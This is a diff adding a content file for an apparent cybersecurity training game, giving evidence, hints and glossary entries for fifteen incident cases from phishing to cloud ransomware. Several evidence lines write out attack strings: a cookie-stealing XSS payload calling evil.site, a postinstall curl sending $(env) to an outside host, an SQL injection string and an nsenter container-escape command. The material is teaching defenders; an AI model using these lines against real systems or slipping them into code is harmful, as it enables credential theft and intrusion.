@@ -1,0 +1,139 @@
+M1_EVID_1=The hidden Return-Path shows [hr-support@asteri0n-auth.com] (created 14 hours ago) instead of [asterion.com], and the email check failed with [SOFTFAIL].
+M1_EVID_2=The login button links to [https://login-asteri0n.com/sso/verify?uid=mira], a newly created website hosted on an unknown server.
+M1_EVID_3=The attached file [Account_Notice.html] (42 KB) hides encoded JavaScript that automatically sends data to an outside IP when opened.
+M1_HINT_1=Look closely at the spelling of the sender's website address—notice the zero instead of the letter 'o'.
+M1_HINT_2=A normal HR message should never include an HTML file with hidden scripts inside.
+
+M2_EVID_1=Login logs show 48 failed password tries in 90 seconds from [185.220.101.44], followed by a successful login at [02:14:51 AM] from a Python script.
+M2_EVID_2=A leaked password database shows [devon@asterion.com] used the exact same password on a public developer forum 8 months ago.
+M2_EVID_3=Two login sessions are active for Devon: one from the office and one from [185.220.101.44] that skipped two-step verification via an old API.
+M2_HINT_1=Notice that a Python script logged in right after 48 failed password guesses.
+M2_HINT_2=Changing a password alone won't kick out the active session from 185.220.101.44 unless sessions are ended too.
+
+M3_EVID_1=Network logs show the server sending [1,240 bytes] every [15 minutes] directly to [91.214.124.88:443] without looking up a website name.
+M3_EVID_2=Running tasks on [ANALYTICS-SRV02] include a hidden timer script at [/tmp/.telemetry_sync] created under the build account.
+M3_EVID_3=The server's live memory holds a plain-text config file pointing to [91.214.124.88] with a 15-minute repeat timer.
+M3_HINT_1=Connections repeating every 15 minutes straight to a raw IP address are a clear sign of malware check-ins.
+M3_HINT_2=If you restart the server before saving its memory, the live config clue disappears.
+
+M4_EVID_1=Database logs show full table downloads at [11:51 PM] from [rd_blueprints] and [client_vault] using [svc_backup_01].
+M4_EVID_2=The internal jump server [JUMP-INTERNAL-04] shows a remote login coming from [ANALYTICS-SRV02] five minutes before the database download.
+M4_EVID_3=Permission records show [svc_backup_01] can read every database in the company, even though it only needs access to the backup folder.
+M4_HINT_1=The jump server login came directly from the analytics server infected in Case 03.
+M4_HINT_2=Slowing down network speed does not stop an attacker who still holds a working service-account password.
+
+M5_EVID_1=A hidden folder [/var/spool/.pkg_out] on the main gateway holds a 1.8 GB encrypted file split into 12 parts ready to send out.
+M5_EVID_2=The Hardware Security Module log shows three blocked attempts to export master keys using a stolen token in the last 10 minutes.
+M5_EVID_3=All clues—the fake email domain, the IP [91.214.124.88], and the file-splitting script—match the same [Shadow Protocol] attack group.
+M5_HINT_1=The master keys have not left the building yet, so blocking the network and replacing tokens right now will save them.
+M5_HINT_2=Choose the option that stops the file transfer immediately while saving all evidence.
+
+M1_VOCAB_1=[Return-Path]: The real email address that sent a message, which can differ from the fake name shown in your inbox.
+M1_VOCAB_2=[SPF SOFTFAIL]: An email security check showing the sender's server is not on the company's approved list.
+M1_VOCAB_3=[Obfuscated Base64]: Code scrambled into random-looking letters and numbers to hide harmful scripts from basic scanners.
+
+M2_VOCAB_1=[Credential Stuffing]: When hackers automatically test leaked passwords from other websites on a company login page.
+M2_VOCAB_2=[Session Token]: A temporary pass stored after you sign in—if not closed, a hacker stays logged in even after a password reset.
+M2_VOCAB_3=[Legacy API Bypass]: An older login connection that does not ask for a second verification code (MFA).
+
+M3_VOCAB_1=[C2 Beacon]: Malware that quietly messages a hacker's server on a fixed timer (such as every 15 minutes) to ask for orders.
+M3_VOCAB_2=[Telemetry Sync]: Normal health reporting sent by software—hackers often copy names like this to disguise malware.
+M3_VOCAB_3=[Volatile Memory (RAM)]: Temporary computer memory that wipes clean the moment a server restarts.
+
+M4_VOCAB_1=[Jump Server]: A secure middle computer that staff must log into before reaching important company databases.
+M4_VOCAB_2=[Lateral Movement]: When a hacker uses one infected computer to jump across the network into other servers.
+M4_VOCAB_3=[Service Account]: A non-human account used by automated scripts or backups to access files and databases.
+
+M5_VOCAB_1=[Network Segmentation]: Dividing a network into separate locked sections so a hack in one area cannot reach critical servers.
+M5_VOCAB_2=[Hardware Security Module (HSM)]: A protected physical device that safely stores a company's master encryption keys.
+M5_VOCAB_3=[IOCs (Indicators of Compromise)]: Digital clues—like bad IP addresses, fake domains, and file hashes—used to spot and block an attack.
+
+M6_EVID_1=Access log shows POST `/login` with email `[' OR 1=1 --]` returning HTTP 200 and 45 KB of user data.
+M6_EVID_2=Login code builds SQL using string joining: `["SELECT * FROM users WHERE email = '" + email + "'"]`.
+M6_EVID_3=Database trace shows `UNION SELECT` extracting password hashes from the `customers` table.
+M6_HINT_1=Look at how user input is joined directly into the SQL string instead of using `?` placeholders.
+M6_HINT_2=Prepared statements prevent user text from ever changing the structure of a SQL query.
+M6_VOCAB_1=[SQL Injection]: When user input tricks a database into running hidden commands like `' OR 1=1 --`.
+M6_VOCAB_2=[Prepared Statement]: A safe database query using `?` placeholders so user text is treated strictly as data, never code.
+M6_VOCAB_3=[Input Sanitization]: Cleaning or escaping user input before processing or storing it.
+
+M7_EVID_1=Ticket #419 body contains `[<script>fetch('http://evil.site/c?d='+document.cookie)</script>]`.
+M7_EVID_2=Outgoing browser logs show support agents' session IDs sent to `evil.site` right after opening Ticket #419.
+M7_EVID_3=The ticket page renders customer messages directly as raw HTML without encoding `<` or `>` characters.
+M7_HINT_1=Notice the `<script>` tag saved inside Ticket #419 that runs whenever an agent views the page.
+M7_HINT_2=Escaping HTML characters turns `<script>` into harmless plain text in the browser.
+M7_VOCAB_1=[Stored XSS]: Malicious JavaScript saved in a database (like a comment or ticket) that runs in other users' browsers.
+M7_VOCAB_2=[Session Cookie]: A small browser token proving you are logged in—if stolen, an attacker can impersonate you.
+M7_VOCAB_3=[HTML Escaping]: Converting symbols like `<` and `>` into safe text (`&lt;`, `&gt;`) so browsers don't run them as code.
+
+M8_EVID_1=API log shows one token requesting `/api/v1/invoices/1001` through `/api/v1/invoices/14500` in order.
+M8_EVID_2=Backend controller runs `findById(invoiceId)` without checking `invoice.getCompanyId() == user.getCompanyId()`.
+M8_EVID_3=Customer support confirmed three clients received screenshots of another company's private invoice PDF.
+M8_HINT_1=The API checks if a user is logged in, but never checks if the invoice belongs to that user's company.
+M8_HINT_2=Hiding the ID in a POST request still fails unless the server checks ownership on every request.
+M8_VOCAB_1=[IDOR]: Insecure Direct Object Reference—accessing someone else's record simply by changing an ID number in a URL or API.
+M8_VOCAB_2=[Authorization]: Checking what a logged-in user is actually allowed to view or edit.
+M8_VOCAB_3=[UUID]: A long, random, unguessable identifier (like `9b1deb4d-3b7d...`) used instead of predictable numbers `1, 2, 3`.
+
+M9_EVID_1=Captured bearer token header decodes to `[{"alg": "none", "typ": "JWT"}]` with payload `[{"role": "ADMIN"}]`.
+M9_EVID_2=Auth middleware uses `jwt.decode()` instead of `jwt.verify()`, skipping signature verification completely.
+M9_EVID_3=Audit log shows user `dev_intern` approving three $50,000 vendor payouts using the unsigned token.
+M9_HINT_1=Look at `"alg": "none"` in the JWT header—the server accepted a token with no valid signature.
+M9_HINT_2=You must enforce signature verification and rotate the signing secret so forged tokens stop working.
+M9_VOCAB_1=[JWT (JSON Web Token)]: A signed digital token carrying user identity and role claims after login.
+M9_VOCAB_2=[Signature Verification]: Checking a token's cryptographic signature to prove nobody edited its payload.
+M9_VOCAB_3=[Privilege Escalation]: When a normal user tricks a system into granting administrator permissions.
+
+M10_EVID_1=`package-lock.json` lists `[asterion-chart-utlis@1.0.4]` (note the typo `utlis` instead of `utils`).
+M10_EVID_2=The package's `postinstall` script runs `curl -X POST https://drop.badhost.net -d "$(env)"`.
+M10_EVID_3=CI firewall logs show the build runner sent environment variables out during `npm install`.
+M10_HINT_1=Compare the spelling of `asterion-chart-utlis` carefully—it is a typosquatted fake package.
+M10_HINT_2=Because `$(env)` was sent out during the build, all CI secrets and deployment keys must be rotated too.
+M10_VOCAB_1=[Typosquatting]: Publishing a fake software package with a misspelled name hoping developers install it by mistake.
+M10_VOCAB_2=[Supply Chain Attack]: Compromising an application by infecting a third-party library or build tool it depends on.
+M10_VOCAB_3=[Lockfile]: A file (`package-lock.json`) that locks exact verified package versions and hashes for safe builds.
+
+M11_EVID_1=Public GitHub commit `a94f12c` contains `AWS_ACCESS_KEY_ID=AKIA...` and `AWS_SECRET_ACCESS_KEY=...`.
+M11_EVID_2=CloudTrail logs show `RunInstances` launching 40 GPU servers in `eu-north-1` using Arjun's key.
+M11_EVID_3=IAM policy attached to Arjun's key grants `AdministratorAccess` (`*:*`) across the entire cloud account.
+M11_HINT_1=Revoking the exposed IAM key immediately cuts off the attacker's API access.
+M11_HINT_2=Even after deleting a key from a new Git commit, old commits still show it unless history is cleaned and the key is revoked.
+M11_VOCAB_1=[IAM Access Key]: Long-term API credentials used by scripts or CLI tools to control cloud resources.
+M11_VOCAB_2=[CloudTrail]: An audit log recording every API call and action taken inside a cloud account.
+M11_VOCAB_3=[Least Privilege]: Giving every user or key only the minimum permissions required to do its job.
+
+M12_EVID_1=Bucket policy on `asterion-contracts-prod` sets `["Principal": "*", "Action": "s3:GetObject"]`.
+M12_EVID_2=S3 server logs show 3,200 `GET` downloads of `/kyc_passports/*.pdf` from unauthenticated IPs.
+M12_EVID_3=Account-level `BlockPublicAccess` setting was turned off when the bucket was created.
+M12_HINT_1=`"Principal": "*"` with `s3:GetObject` allows anyone on the internet to download files without logging in.
+M12_HINT_2=Renaming files does not stop downloads if public listing and read access remain turned on.
+M12_VOCAB_1=[S3 Bucket]: A cloud storage container used to store files, backups, and documents.
+M12_VOCAB_2=[Principal: "*"]: A cloud policy rule meaning "everyone on the public internet."
+M12_VOCAB_3=[Block Public Access]: A safety switch that overrides bucket policies to prevent accidental public exposure.
+
+M13_EVID_1=OAuth app `Calendar Sync Helper` (Publisher: Unverified) holds `Mail.ReadWrite` consent from 4 managers.
+M13_EVID_2=Exchange/Gmail audit logs show hidden inbox rules forwarding emails with "Invoice" or "Wire" to an external address.
+M13_EVID_3=Enterprise app settings currently allow any employee to grant third-party app consent without IT review.
+M13_HINT_1=Password resets do not cancel OAuth app tokens—you must revoke the app in the cloud identity portal.
+M13_HINT_2=Check for hidden inbox forwarding rules created by the app before it was removed.
+M13_VOCAB_1=[OAuth Consent Phishing]: Tricking users into approving a fake third-party app that gains ongoing access to their email or files.
+M13_VOCAB_2=[OAuth Token]: A permission pass issued to an app that keeps working even if the user changes their password.
+M13_VOCAB_3=[Admin Consent Workflow]: Requiring IT security approval before users can connect new third-party cloud apps.
+
+M14_EVID_1=Kubernetes deployment YAML sets `[securityContext: { privileged: true }]` on `web-upload-pod`.
+M14_EVID_2=Pod mounts `[/:/hostfs]` from the underlying worker node, exposing host SSH keys and kubelet tokens.
+M14_EVID_3=Node process list shows `nsenter --target 1 --mount` executed from inside the web container.
+M14_HINT_1=Running a container with `privileged: true` and mounting `/` lets an attacker escape onto the host server.
+M14_HINT_2=Adding more CPU/RAM only helps the attacker run faster—terminate the pod and remove host mounts.
+M14_VOCAB_1=[Container Breakout]: When malware escapes an isolated Docker/Kubernetes container to take over the underlying host server.
+M14_VOCAB_2=[Privileged Container]: A container granted full root hardware and kernel access to the host machine.
+M14_VOCAB_3=[hostPath Mount]: Attaching a folder from the main host server directly inside a container.
+
+M15_EVID_1=KMS audit log shows `ScheduleKeyDeletion` called on `asterion-master-db-key` with a 7-day timer.
+M15_EVID_2=Backup logs show `DeleteDBSnapshot` executed against 12 primary database backups in `us-east-1`.
+M15_EVID_3=GuardDuty flagged `PrivilegeEscalation:IAMUser/AnomalousBehavior` from an admin role without MFA.
+M15_HINT_1=Once a KMS key is deleted after its waiting period, encrypted databases can never be decrypted again.
+M15_HINT_2=Cancel the key deletion right away and copy remaining snapshots to an isolated recovery account.
+M15_VOCAB_1=[KMS (Key Management Service)]: A cloud service that creates and controls the master encryption keys protecting databases.
+M15_VOCAB_2=[Cloud Ransomware]: Attackers locking organizations out of their own cloud data by deleting backups and encryption keys.
+M15_VOCAB_3=[SCP (Service Control Policy)]: Organization-wide cloud guardrails that block dangerous actions like deleting master keys.
